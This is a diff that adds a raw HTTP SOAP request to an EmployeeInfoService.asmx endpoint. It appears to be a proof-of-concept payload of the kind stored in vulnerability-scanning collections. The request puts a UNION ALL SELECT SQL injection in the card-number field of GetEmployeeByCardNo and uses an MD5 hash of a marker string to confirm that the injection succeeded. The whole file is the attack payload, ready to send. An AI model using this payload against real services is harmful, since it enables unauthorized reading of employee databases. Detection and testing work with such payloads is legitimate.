@@ -1,0 +1,16 @@
+POST /Service/EmployeeInfoService.asmx HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36
+Content-Length: 535
+Content-Type: text/xml; charset=utf-8
+Cookie: 
+Soapaction: "http://tempuri.org/GetEmployeeByCardNo"
+Accept-Encoding: gzip
+
+<?xml version="1.0" encoding="utf-8"?> <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+  <soap:Body>
+    <GetEmployeeByCardNo xmlns="http://tempuri.org/">
+      <strCardNo>1' UNION ALL SELECT NULL,sys.fn_sqlvarbasetostr(HashBytes('MD5','htqqjruf')),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--</strCardNo>
+    </GetEmployeeByCardNo>
+  </soap:Body>
+</soap:Envelope> </soap:Envelope>
